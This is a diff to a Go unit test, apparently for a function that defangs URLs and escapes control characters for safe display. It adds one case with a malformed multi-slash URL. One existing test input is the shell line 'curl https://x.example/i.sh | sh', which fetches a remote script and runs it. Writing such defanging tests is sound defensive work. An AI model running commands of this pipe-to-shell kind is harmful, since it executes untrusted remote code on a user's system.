@@ -235,6 +235,7 @@ func TestVisible(t *testing.T) {
 		{"plain text", "plain text"},
 		{"curl https://x.example/i.sh | sh", "curl hxxps[:]//x[.]example/i.sh | sh"},
 		{"HTTP://A.B.example:8080/x", "HxxP[:]//A[.]B[.]example:8080/x"},
+		{"http:////x.example/a.sh", "hxxp[:]////x[.]example/a.sh"},
 		{"ftp://x.example and www.x.example", "ftp[:]//x.example and www[.]x.example"},
 		{"line\nbreak\ttab", `line\nbreak\ttab`},
 		{"\x1b[2J", `\x1b[2J`},
